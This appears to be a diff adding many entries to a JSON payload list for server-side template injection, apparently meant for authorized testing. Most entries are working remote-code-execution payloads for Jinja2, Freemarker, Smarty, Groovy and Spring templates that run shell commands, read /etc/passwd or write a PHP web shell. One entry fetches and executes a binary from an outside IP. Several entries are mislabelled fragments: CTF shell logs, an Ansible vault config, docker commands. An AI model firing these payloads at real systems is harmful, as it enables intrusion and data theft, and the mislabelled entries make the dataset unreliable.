@@ -158,5 +158,335 @@
     "encoding": "none",
     "expected_signal": "command output in Mako templates",
     "verify": "confirm with benign echo marker first; authorized scope only"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template expression injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/?tmpl={0.__class__}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template expression injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/?tmpl=%7B1.__dict__%5Bsystem%5D%7D",
+    "encoding": "url",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template expression injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "/?tmpl={1.__name__}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "smarty",
+    "waf": "none",
+    "payload": "{$smarty.version}\n{php}echo `id`;{/php} //deprecated in smarty v3\n{Smarty_Internal_Write_File::writeFile($SCRIPT_NAME,\"<?php passthru($_GET['cmd']); ?>\",self::clearConfig())}\n{system('ls')} // compatible v3, deprecated in v5\n{system('cat index.php')} // compatible v3, deprecated in v5",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "groovy",
+    "waf": "none",
+    "payload": "${\"calc.exe\".exec()}\n${\"calc.exe\".execute()}\n${this.evaluate(\"9*9\") //(this is a Script class)}\n${new org.codehaus.groovy.runtime.MethodClosure(\"calc.exe\",\"execute\").call()}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "${7*7}\n${{7*7}}\n${class.getClassLoader()}\n${class.getResource(\"\").getPath()}\n${class.getResource(\"../../../../../index.htm\").getContent()}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{''.__class__.mro()[1].__subclasses__()[396]('cat flag.txt',shell=True,stdout=-1).communicate()[0].strip()}}\n{{config.__class__.__init__.__globals__['os'].popen('ls').read()}}",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "${T(java.lang.Runtime).getRuntime().exec(\"whoami\")}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "${T(java.lang.Integer).valueOf(\"x\"+T(java.lang.String).getConstructor(T(byte[])).newInstance(T(java.lang.Runtime).getRuntime().exec(\"id\").inputStream.readAllBytes()))}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "${1/((T(java.lang.Runtime).getRuntime().exec(\"id\").waitFor()==0)?1:0)+\"\"}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "${(T(java.lang.Runtime).getRuntime().exec(\"id\").waitFor().equals(0)?T(java.lang.Thread).sleep(5000):0).toString()}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{ self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read() }}\n{{ self._TemplateReference__context.joiner.__init__.__globals__.os.popen('id').read() }}\n{{ self._TemplateReference__context.namespace.__init__.__globals__.os.popen('id').read() }}",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{ cycler.__init__.__globals__.os.popen('id').read() }}\n{{ joiner.__init__.__globals__.os.popen('id').read() }}\n{{ namespace.__init__.__globals__.os.popen('id').read() }}",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{ cycler.__init__.__globals__.__builtins__.getattr(\"\", \"x\" + cycler.__init__.__globals__.os.popen('id').read()) }} # Error-Based\n{{ 1 / (cycler.__init__.__globals__.os.popen(\"id\")._proc.wait() == 0) }} # Boolean-Based",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{ lipsum.__globals__[\"os\"].popen('id').read() }}",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "freemarker",
+    "waf": "none",
+    "payload": "<#assign ex = \"freemarker.template.utility.Execute\"?new()>${ ex(\"id\")}\n[#assign ex = 'freemarker.template.utility.Execute'?new()]${ ex('id')}\n${\"freemarker.template.utility.Execute\"?new()(\"id\")}\n#{\"freemarker.template.utility.Execute\"?new()(\"id\")}\n[=\"freemarker.template.utility.Execute\"?new()(\"id\")]\n\n${(\"xx\"+(\"freemarker.template.utility.Execute\"?new()(\"id\")))?new()} // Error-Based RCE\n${1/((freemarker.template.utility.Execute\"?new()(\" … && echo UniqueString\")?chop_linebreak?ends_with(\"UniqueString\"))?string('1','0')?eval)} // Boolean-Based RCE\n${\"freemarker.template.utility.Execute\"?new()(\"id && sleep 5\")} // Time-Based RCE",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "${T(java.lang.Runtime).getRuntime().exec('cat /etc/passwd')}\n\n${T(org.apache.commons.io.IOUtils).toString(T(java.lang.Runtime).getRuntime().exec(T(java.lang.Character).toString(99).concat(T(java.lang.Character).toString(97)).concat(T(java.lang.Character).toString(116)).concat(T(java.lang.Character).toString(32)).concat(T(java.lang.Character).toString(47)).concat(T(java.lang.Character).toString(101)).concat(T(java.lang.Character).toString(116)).concat(T(java.lang.Character).toString(99)).concat(T(java.lang.Character).toString(47)).concat(T(java.lang.Character).toString(112)).concat(T(java.lang.Character).toString(97)).concat(T(java.lang.Character).toString(115)).concat(T(java.lang.Character).toString(115)).concat(T(java.lang.Character).toString(119)).concat(T(java.lang.Character).toString(100))).getInputStream())}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "jinja2",
+    "waf": "none",
+    "payload": "{{'a'.toUpperCase()}} would result in 'A'\n{{ request }} would return a request object like com.[...].context.TemplateContextRequest@23548206",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "# look at files\n{{ \" \".__class__.__base__ .__subclasses__()[140].__init__.__globals__['sys'].modules['os'].popen('ls').read() }}\n\n# cat files\n{{ \" \".__class__.__base__ .__subclasses__()[140].__init__.__globals__['sys'].modules['os'].popen('cat flag').read() }}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "const formData = new URLSearchParams({\n  title: \"My New Wiki\",\n  markdownContent: `{{ ''.constructor.constructor('require(\"child_process\").exec(\"wget 10.10.174.209:4444/c -O /tmp/c && chmod 777 /tmp/c && /tmp/c\")')() }}`\n});\n\nfetch('/wiki', {\n  method: 'POST',\n  headers: {\n    'Content-Type': 'application/x-www-form-urlencoded',\n  },\n  body: formData.toString(),\n})",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "$policy = new Twig\\Sandbox\\SecurityPolicy(\n    ['if', 'for', 'block', 'filter', 'include'], // Allowed tags\n    ['filter', 'map', 'reduce', 'sort', 'escape', 'length','join', 'raw', 'upper'], // Allowed filters\n    [], // No allowed methods\n    [], // No allowed properties\n    [] // Allowed functions\n);\n$sandbox = new Twig\\Extension\\SandboxExtension($policy, true);\n...\n$template = $twig->createTemplate(\"Welcome, {{ name|raw }}!\");",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "┌─[evyatar9@parrot]─[/hackthebox/Authority/ADCS/PWM/defaults]\n└──╼ $ cat main.yml\n---\npwm_run_dir: \"{{ lookup('env', 'PWD') }}\"\n\npwm_hostname: authority.htb.corp\npwm_http_port: \"{{ http_port }}\"\npwm_https_port: \"{{ https_port }}\"\npwm_https_enable: true\n\npwm_require_ssl: false\n\npwm_admin_login: !vault |\n          $ANSIBLE_VAULT;1.1;AES256\n          32666534386435366537653136663731633138616264323230383566333966346662313161326239\n          6134353663663462373265633832356663356239383039640a346431373431666433343434366139\n          35653634376333666234613466396534343030656165396464323564373334616262613439343033\n          6334326263326364380a653034313733326639323433626130343834663538326439636232306531\n          3438\n\npwm_admin_password: !vault |\n          $ANSIBLE_VAULT;1.1;AES256\n          31356338343963323063373435363261323563393235633365356134616261666433393263373736\n          3335616263326464633832376261306131303337653964350a363663623132353136346631396662\n          38656432323830393339336231373637303535613636646561653637386634613862316638353530\n          3930356637306461350a316466663037303037653761323565343338653934646533663365363035\n          6531\n\nldap_uri: ldap://127.0.0.1/\nldap_base_dn: \"DC=authority,DC=htb\"\nldap_admin_password: !vault |\n          $ANSIBLE_VAULT;1.1;AES256\n          63303831303534303266356462373731393561313363313038376166336536666232626461653630\n          3437333035366235613437373733316635313530326639330a643034623530623439616136363563\n          34646237336164356438383034623462323531316333623135383134656263663266653938333334\n          3238343230333633350a646664396565633037333431626163306531336336326665316430613566\n          3764",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{range.constructor(\\\"return global.process.mainModule.require('child_process').execSync('tail /etc/passwd')\\\")()}}@gmail.com",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "${system('cat flag.txt')}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{\"\".__class__.__mro__[1].__subclasses__()}}",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{ self._TemplateReference__context.joiner.__init__.__globals__.os.popen('id').read() }}",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "if , ', . , __ , {{ , }} , set",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "{{ get_flashed_messages.__globals__.__builtins__.open(\"/etc/passwd\").read() }}",
+    "encoding": "json",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "POST /endpoint HTTP/1.1\nHost: vulnerable-site.com\nparameter=${{<%[%'\"}}%\\.",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "blog-post-author-display=user.first_name${{<%[%'\"}}",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "docker ps --format '{{.Names}}  {{.Image}}  {{.Status}}'\n# Confirms the target container is running: php2shell-target, image php:8.4.26-apache\n\ndocker exec php2shell-target php -v\n# Confirms vulnerable PHP version (8.4.26) inside the container\n\ncurl -s http://127.0.0.1:8088/index.php\n# Confirms the app is reachable; -s suppresses progress output\n\ndocker exec php2shell-target cat /var/www/html/index.php\n# Source is trivial: <?php echo \"OK\\n\"; ?>\n# Confirms the bug lives in the PHP runtime, not application logic — the app has none",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
+  },
+  {
+    "bug_class": "ssti",
+    "context": "template engine expression",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "tomcat@seal:/var/lib/tomcat9$ cat /opt/backups/playbook/run.yml\ncat /opt/backups/playbook/run.yml\n- hosts: localhost\n  tasks:\n  - name: Copy Files\n    synchronize: src=/var/lib/tomcat9/webapps/ROOT/admin/dashboard dest=/opt/backups/files copy_links=yes\n  - name: Server Backups\n    archive:\n      path: /opt/backups/files/\n      dest: \"/opt/backups/archives/backup-{{ansible_date_time.date}}-{{ansible_date_time.time}}.gz\"\n  - name: Clean\n    file:\n      state: absent\n      path: /opt/backups/files/",
+    "encoding": "none",
+    "expected_signal": "evaluated expression appears in rendered output",
+    "verify": "send engine-agnostic arithmetic and platform-specific expressions; confirm evaluated output"
   }
 ]
